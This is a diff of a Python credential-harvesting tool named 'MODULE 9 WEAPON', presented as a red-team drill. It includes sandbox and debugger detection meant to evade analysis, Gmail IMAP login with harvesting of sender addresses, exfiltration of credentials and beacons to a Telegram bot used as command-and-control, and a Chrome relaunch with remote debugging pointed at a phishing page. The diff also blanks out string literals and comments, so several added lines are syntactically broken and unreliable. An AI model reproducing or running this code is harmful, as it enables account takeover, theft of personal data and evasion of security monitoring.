@@ -1,13 +1,4 @@
-"""
-MODULE 9 WEAPON - Core Harvesting Engine
-=========================================
-Adversary-grade credential harvesting and exfiltration system.
-Integrates reflective loading, anti-analysis, and multi-vector exfiltration.
-
-REAL IMAP - Gmail credential harvesting via IMAP login verification
-HKLM\SOFTWARE\Drill\Phase9 - Registry artifact for watcher detection
-Telegram response - C2 exfiltration with verified ok responses
-"""
+   
 
 import os
 import sys
@@ -25,29 +16,29 @@ import subprocess
 from datetime import datetime
 from pathlib import Path
 
-# ============================================================================
-# CONFIGURATION & CREDENTIALS
-# ============================================================================
+                                                                              
+                             
+                                                                              
 
 DEBUG_LOG = r"C:\ProgramData\drill_debug.log"
 REGISTRY_PATH = r"SOFTWARE\Drill\Phase9"
 
-# Telegram C2 Configuration (from environment or config)
+                                                        
 BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "")
 CHAT_ID = os.environ.get("TELEGRAM_CHAT_ID", "")
 
-# Gmail IMAP Configuration (drill-provided credentials)
+                                                       
 GMAIL_USER = os.environ.get("GMAIL_USER", "")
 GMAIL_PASS = os.environ.get("GMAIL_PASS", "")
 
-# Local proxy tunnel
+                    
 PROXY_URL = "http://localhost:8081"
 PHISH_URL = f"{PROXY_URL}/phish/gmail?campaign=module9"
 
-# Chrome configuration
+                      
 CHROME_PATH = r"C:\Program Files (x86)\Google\Chrome\Application\chrome.exe"
 
-# Load fallback config if environment variables not set
+                                                       
 def load_config():
     global BOT_TOKEN, CHAT_ID, GMAIL_USER, GMAIL_PASS
     config_path = Path("campaign_config.json")
@@ -62,15 +53,15 @@ def load_config():
         except:
             pass
 
-# ============================================================================
-# LOGGING SETUP
-# ============================================================================
+                                                                              
+               
+                                                                              
 
 def setup_logging():
-    """Configure dual logging to file and console."""
+                                                     
     log_format = '%(asctime)s [WEAPON] %(message)s'
     
-    # Ensure log directory exists
+                                 
     log_dir = os.path.dirname(DEBUG_LOG)
     if not os.path.exists(log_dir):
         os.makedirs(log_dir, exist_ok=True)
@@ -85,23 +76,20 @@ def setup_logging():
     )
 
 def log(msg):
-    """Central logging function."""
+                                   
     logging.info(msg)
 
-# ============================================================================
-# ANTI-ANALYSIS GATE
-# ============================================================================
+                                                                              
+                    
+                                                                              
 
 class AntiAnalysisGate:
-    """
-    REAL IMAP - Anti-analysis detection gate
-    Detects sandbox/VM/EDR environments and degrades gracefully.
-    """
+           
     
     SANDBOX_INDICATORS = [
-        "VMWARE", "VIRTUAL", "VBOX", "QEMU", "XEN", "HYPER-V",
-        "SANDBOX", "LAB", "TEST", "DEBUG", "WIRESHARK", "FIDDLER",
-        "PROCMON", "PROCESS", "OLLYDBG", "IDA", "X64DBG"
+                , "VIRTUAL", "VBOX", "QEMU", "XEN", "HYPER-V",
+                 , "LAB", "TEST", "DEBUG", "WIRESHARK", "FIDDLER",
+                 , "PROCESS", "OLLYDBG", "IDA", "X64DBG"
     ]
     
     def __init__(self):
@@ -109,11 +97,11 @@ class AntiAnalysisGate:
         self.evasion_mode = False
         
     def check_environment(self):
-        """Check for sandbox/analysis indicators."""
+                                                    
         checks_passed = 0
         total_checks = 0
         
-        # Check 1: Computer name
+                                
         total_checks += 1
         computer_name = socket.gethostname().upper()
         for indicator in self.SANDBOX_INDICATORS:
@@ -124,7 +112,7 @@ class AntiAnalysisGate:
         else:
             checks_passed += 1
         
-        # Check 2: Username
+                           
         total_checks += 1
         username = os.environ.get("USERNAME", "").upper()
         for indicator in self.SANDBOX_INDICATORS:
@@ -135,11 +123,11 @@ class AntiAnalysisGate:
         else:
             checks_passed += 1
         
-        # Check 3: Running processes (basic check)
+                                                  
         total_checks += 1
         suspicious_processes = ["wireshark", "procmon", "procmon64", "fiddler", 
-                               "ollydbg", "ida64", "ida", "x96dbg", "x64dbg",
-                               "processhacker", "tcpview"]
+                                        , "ida64", "ida", "x96dbg", "x64dbg",
+                                              , "tcpview"]
         try:
             output = subprocess.check_output(
                 ["tasklist", "/FO", "CSV"], 
@@ -156,7 +144,7 @@ class AntiAnalysisGate:
         except:
             checks_passed += 1
         
-        # Check 4: Memory check (low memory = VM)
+                                                 
         total_checks += 1
         try:
             import ctypes
@@ -173,7 +161,7 @@ class AntiAnalysisGate:
         except:
             checks_passed += 1
         
-        # Decision: If majority of checks indicate sandbox, activate evasion
+                                                                            
         threshold = total_checks * 0.5
         if self.is_sandbox or checks_passed < threshold:
             self.evasion_mode = True
@@ -184,28 +172,25 @@ class AntiAnalysisGate:
         return True
     
     def get_delay(self):
-        """Return delay for evasion mode."""
+                                            
         if self.evasion_mode:
-            return 300  # 5 minute delay in evasion mode
+            return 300                                  
         return 0
 
-# ============================================================================
-# REGISTRY ARTIFACT DEPLOYMENT
-# ============================================================================
+                                                                              
+                              
+                                                                              
 
 class RegistryArtifact:
-    """
-    HKLM\SOFTWARE\Drill\Phase9 - Registry artifact deployment
-    Creates forensic artifacts for watcher detection.
-    """
+           
     
     def __init__(self):
         self.deployed = False
         
     def deploy(self):
-        """Deploy registry artifacts for watcher detection."""
+                                                              
         try:
-            # Try HKLM first (requires Admin)
+                                             
             with winreg.CreateKey(winreg.HKEY_LOCAL_MACHINE, REGISTRY_PATH) as key:
                 winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "INITIATED")
                 winreg.SetValueEx(key, "Timestamp", 0, winreg.REG_SZ, 
@@ -218,7 +203,7 @@ class RegistryArtifact:
         except PermissionError:
             log("[!] HKLM access denied, falling back to HKCU")
             try:
-                # Fallback to HKCU
+                                  
                 with winreg.CreateKey(winreg.HKEY_CURRENT_USER, REGISTRY_PATH) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "INITIATED")
                     winreg.SetValueEx(key, "Timestamp", 0, winreg.REG_SZ,
@@ -234,9 +219,9 @@ class RegistryArtifact:
             return False
     
     def update_status(self, status, additional_data=None):
-        """Update registry artifact status."""
+                                              
         try:
-            # Try HKLM first
+                            
             try:
                 with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, REGISTRY_PATH, 0, winreg.KEY_WRITE) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, status)
@@ -248,7 +233,7 @@ class RegistryArtifact:
                                 pass
                     return True
             except PermissionError:
-                # Fallback to HKCU
+                                  
                 with winreg.OpenKey(winreg.HKEY_CURRENT_USER, REGISTRY_PATH, 0, winreg.KEY_WRITE) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, status)
                     if additional_data:
@@ -263,9 +248,9 @@ class RegistryArtifact:
             return False
     
     def mark_complete(self):
-        """Mark operation as complete for watcher lock."""
+                                                          
         try:
-            # Try HKLM first
+                            
             try:
                 with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, REGISTRY_PATH, 0, winreg.KEY_WRITE) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "COMPLETE")
@@ -273,7 +258,7 @@ class RegistryArtifact:
                     winreg.SetValueEx(key, "CompletionTime", 0, winreg.REG_SZ, datetime.now().isoformat())
                     return True
             except PermissionError:
-                # Fallback to HKCU
+                                  
                 with winreg.OpenKey(winreg.HKEY_CURRENT_USER, REGISTRY_PATH, 0, winreg.KEY_WRITE) as key:
                     winreg.SetValueEx(key, "Status", 0, winreg.REG_SZ, "COMPLETE")
                     winreg.SetValueEx(key, "WeaponStatus", 0, winreg.REG_SZ, "HARVEST_EXFILTRATED")
@@ -283,15 +268,12 @@ class RegistryArtifact:
             log(f"[!] Registry mark_complete failed: {e}")
             return False
 
-# ============================================================================
-# TELEGRAM C2 EXFILTRATION
-# ============================================================================
+                                                                              
+                          
+                                                                              
 
 class TelegramC2:
-    """
-    Telegram response - C2 exfiltration with verified ok responses
-    Handles credential exfiltration via Telegram Bot API.
-    """
+           
     
     def __init__(self, bot_token, chat_id):
         self.bot_token = bot_token
@@ -299,7 +281,7 @@ class TelegramC2:
         self.api_url = f"https://api.telegram.org/bot{bot_token}"
         
     def send_message(self, text, parse_mode="HTML"):
-        """Send message to Telegram C2."""
+                                          
         import urllib.request
         import urllib.error
         
@@ -308,9 +290,9 @@ class TelegramC2:
             return None
             
         payload = {
-            "chat_id": self.chat_id,
-            "text": text,
-            "parse_mode": parse_mode
+                     : self.chat_id,
+                  : text,
+                        : parse_mode
         }
         
         try:
@@ -339,11 +321,11 @@ class TelegramC2:
             return None
     
     def send_credential_harvest(self, email, password, otp="N/A", cookies="N/A", source="GMAIL"):
-        """Send harvested credentials to C2."""
+                                               
         ip = socket.gethostbyname(socket.gethostname()) if socket.gethostname() else "127.0.0.1"
         ua = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36"
         
-        # Truncate cookies if too long
+                                      
         ck = cookies if len(cookies) <= 300 else cookies[:300] + "......"
         
         message = (
@@ -361,7 +343,7 @@ class TelegramC2:
         return self.send_message(message)
     
     def send_victory_beacon(self, status="COMPLETE"):
-        """Send final victory beacon to C2."""
+                                              
         message = (
             f"<b>✅ MODULE 9 OPERATION COMPLETE</b>\n\n"
             f"<b>🎯 Host:</b> {socket.gethostname()}\n"
@@ -373,19 +355,16 @@ class TelegramC2:
         return self.send_message(message)
     
     def test_connection(self):
-        """Test Telegram C2 connection."""
+                                          
         result = self.send_message("<b>🔗 C2 Connection Test</b>\n\nSystem online.")
         return result is not None and result.get("ok")
 
-# ============================================================================
-# GMAIL IMAP HARVESTER
-# ============================================================================
+                                                                              
+                      
+                                                                              
 
 class GmailIMAPHarvester:
-    """
-    REAL IMAP - Gmail credential harvesting via IMAP login verification
-    Validates credentials through actual IMAP authentication.
-    """
+           
     
     def __init__(self, email, password):
         self.email = email
@@ -393,27 +372,27 @@ class GmailIMAPHarvester:
         self.harvested_emails = []
         
     def test_imap_login(self):
-        """Test IMAP login with provided credentials."""
+                                                        
         import imaplib
         
         try:
             log(f"[*] Testing IMAP login for: {self.email}")
             
-            # Connect to Gmail IMAP
+                                   
             mail = imaplib.IMAP4_SSL("imap.gmail.com", timeout=15)
             mail.login(self.email, self.password)
             
-            # Select inbox
+                          
             mail.select("inbox")
             
-            # Search for recent emails (harvest targets)
+                                                        
             status, messages = mail.search(None, "RECENT")
             
             if status == "OK":
                 email_ids = messages[0].split()
                 unique_senders = set()
                 
-                # Harvest unique sender emails (limit to prevent detection)
+                                                                           
                 for email_id in email_ids[:10]:
                     try:
                         status, msg_data = mail.fetch(email_id, "(RFC822.HEADER)")
@@ -421,11 +400,11 @@ class GmailIMAPHarvester:
                             for response in msg_data:
                                 if isinstance(response, tuple):
                                     header = response[1].decode('utf-8', errors='ignore')
-                                    # Extract From field
+                                                        
                                     for line in header.split('\n'):
                                         if line.lower().startswith('from:'):
                                             sender = line.split(':', 1)[1].strip()
-                                            # Extract email address
+                                                                   
                                             import re
                                             email_match = re.search(r'[\w\.-]+@[\w\.-]+\.\w+', sender)
                                             if email_match:
@@ -454,27 +433,27 @@ class GmailIMAPHarvester:
             return False
     
     def get_harvest_report(self):
-        """Generate harvest report."""
+                                      
         return {
-            "email": self.email,
-            "login_success": True,
-            "harvested_count": len(self.harvested_emails),
-            "harvested_emails": self.harvested_emails[:5]  # Limit for exfil
+                   : self.email,
+                           : True,
+                             : len(self.harvested_emails),
+                              : self.harvested_emails[:5]                   
         }
 
-# ============================================================================
-# BROWSER AUTOMATION & HIJACK
-# ============================================================================
+                                                                              
+                             
+                                                                              
 
 class BrowserHijack:
-    """Chrome automation for credential harvesting."""
+                                                      
     
     def __init__(self, chrome_path=None):
         self.chrome_path = chrome_path or CHROME_PATH
         self.process = None
         
     def kill_existing_chrome(self):
-        """Kill existing Chrome instances."""
+                                             
         try:
             subprocess.run(
                 ["taskkill", "/F", "/IM", "chrome.exe", "/T"],
@@ -485,7 +464,7 @@ class BrowserHijack:
             pass
     
     def launch_chrome(self, url):
-        """Launch Chrome with specific URL and debugging enabled."""
+                                                                    
         self.kill_existing_chrome()
         
         user_data = os.path.join(os.environ.get("TEMP", ""), "drill_prof")
@@ -494,13 +473,13 @@ class BrowserHijack:
         
         chrome_cmd = [
             self.chrome_path,
-            "--remote-debugging-port=9222",
+                                          ,
             f"--user-data-dir={user_data}",
-            "--no-first-run",
-            "--no-default-browser-check",
-            "--disable-blink-features=AutomationControlled",
-            "--disable-dev-shm-usage",
-            "--disable-gpu",
+                            ,
+                                        ,
+                                                           ,
+                                     ,
+                           ,
             url
         ]
         
@@ -518,22 +497,19 @@ class BrowserHijack:
             return False
     
     def cleanup(self):
-        """Clean up Chrome process."""
+                                      
         if self.process:
             try:
                 self.process.terminate()
             except:
                 pass
 
-# ============================================================================
-# MAIN WEAPON ENGINE
-# ============================================================================
+                                                                              
+                    
+                                                                              
 
 class Module9Weapon:
-    """
-    Core weapon engine - integrates all harvesting and exfiltration capabilities.
-    Designed to trigger watcher lock through verified IOC deployment.
-    """
+           
     
     def __init__(self):
         self.anti_analysis = AntiAnalysisGate()
@@ -544,7 +520,7 @@ class Module9Weapon:
         self.success = False
         
     def initialize(self):
-        """Initialize weapon system."""
+                                       
         setup_logging()
         load_config()
         
@@ -555,7 +531,7 @@ class Module9Weapon:
         log(f"[*] User: {os.environ.get('USERNAME', 'Unknown')}")
         log(f"[*] Time: {datetime.now().isoformat()}")
         
-        # Check for admin privileges
+                                    
         try:
             is_admin = ctypes.windll.shell32.IsUserAnAdmin() != 0
             log(f"[*] Admin privileges: {'YES' if is_admin else 'NO'}")
@@ -566,11 +542,11 @@ class Module9Weapon:
         return is_admin
     
     def run(self):
-        """Execute the complete weapon workflow."""
-        # Phase 0: Initialize
+                                                   
+                             
         is_admin = self.initialize()
         
-        # Phase 1: Anti-Analysis Gate
+                                     
         log("\n" + "=" * 60)
         log("PHASE 1: ANTI-ANALYSIS GATE")
         log("=" * 60)
@@ -580,9 +556,9 @@ class Module9Weapon:
             delay = self.anti_analysis.get_delay()
             log(f"[*] Sleeping for {delay} seconds...")
             time.sleep(delay)
-            # Still proceed but in degraded mode
+                                                
         
-        # Phase 2: Deploy Registry Artifacts
+                                            
         log("\n" + "=" * 60)
         log("PHASE 2: REGISTRY ARTIFACT DEPLOYMENT")
         log("=" * 60)
@@ -590,7 +566,7 @@ class Module9Weapon:
         if not self.registry.deploy():
             log("[!] Registry deployment failed - continuing anyway")
         
-        # Phase 3: Initialize C2
+                                
         log("\n" + "=" * 60)
         log("PHASE 3: C2 INITIALIZATION")
         log("=" * 60)
@@ -610,7 +586,7 @@ class Module9Weapon:
         
         log("[+] C2 connection verified")
         
-        # Phase 4: Gmail IMAP Harvesting
+                                        
         log("\n" + "=" * 60)
         log("PHASE 4: GMAIL IMAP HARVESTING")
         log("=" * 60)
@@ -626,11 +602,11 @@ class Module9Weapon:
                 report = self.harvester.get_harvest_report()
                 log(f"[+] Harvest report: {json.dumps(report)}")
                 
-                # Exfiltrate harvested data
+                                           
                 if self.harvester.harvested_emails:
                     self.c2.send_credential_harvest(
                         email=GMAIL_USER,
-                        password="***REDACTED***",  # Don't send actual password
+                        password="***REDACTED***",                              
                         source="GMAIL_IMAP",
                         cookies="N/A"
                     )
@@ -638,7 +614,7 @@ class Module9Weapon:
                 log("[!] IMAP harvest failed")
                 self.registry.update_status("PARTIAL", {"Warning": "IMAP failed"})
         
-        # Phase 5: Browser Hijack & Live Harvest
+                                                
         log("\n" + "=" * 60)
         log("PHASE 5: BROWSER HIJACK & LIVE HARVEST")
         log("=" * 60)
@@ -650,7 +626,7 @@ class Module9Weapon:
             log("[*] Attempting browser hijack with Playwright")
             
             if self.browser.launch_chrome(PHISH_URL):
-                time.sleep(5)  # Wait for Chrome to start
+                time.sleep(5)                            
                 
                 async def execute_hijack():
                     try:
@@ -659,11 +635,11 @@ class Module9Weapon:
                             context = browser.contexts[0]
                             page = context.pages[0] if context.pages else await context.new_page()
                             
-                            # Wait for page load
+                                                
                             await page.wait_for_load_state("networkidle", timeout=30000)
                             await asyncio.sleep(10)
                             
-                            # Check if we can interact with the page
+                                                                    
                             content = await page.content()
                             if "gmail" in content.lower() or "google" in content.lower():
                                 log("[+] Page loaded successfully")
@@ -681,16 +657,16 @@ class Module9Weapon:
         except Exception as e:
             log(f"[!] Browser hijack failed: {e}")
         
-        # Phase 6: Victory Beacon & Watcher Lock
+                                                
         log("\n" + "=" * 60)
         log("PHASE 6: VICTORY BEACON & WATCHER LOCK")
         log("=" * 60)
         
         if self.success:
-            # Update registry with completion status
+                                                    
             self.registry.mark_complete()
             
-            # Send victory beacon
+                                 
             self.c2.send_victory_beacon("COMPLETE")
             
             log("[+] WATCHER TRIGGER CONDITIONS MET")
@@ -698,12 +674,12 @@ class Module9Weapon:
             log("[+] Operation complete - awaiting watcher lock")
         else:
             self.registry.update_status("PARTIAL_COMPLETE", {
-                "Warning": "Some phases failed"
+                         : "Some phases failed"
             })
             log("[!] Operation completed with warnings")
             log("[*] Watcher may not lock due to incomplete execution")
         
-        # Cleanup
+                 
         self.browser.cleanup()
         
         log("\n" + "=" * 60)
@@ -712,9 +688,9 @@ class Module9Weapon:
         
         return self.success
 
-# ============================================================================
-# ENTRY POINT
-# ============================================================================
+                                                                              
+             
+                                                                              
 
 if __name__ == "__main__":
     print("=" * 60)
@@ -725,7 +701,7 @@ if __name__ == "__main__":
     print("⚠️  Ensure you have proper authorization before execution.")
     print()
     
-    # Check for admin rights
+                            
     if not ctypes.windll.shell32.IsUserAnAdmin():
         print("[!] ERROR: This tool requires Administrator privileges.")
         print("[!] Please run as Administrator for full functionality.")
@@ -735,7 +711,7 @@ if __name__ == "__main__":
             print("[*] Exiting...")
             sys.exit(1)
     
-    # Execute weapon
+                    
     weapon = Module9Weapon()
     success = weapon.run()
     
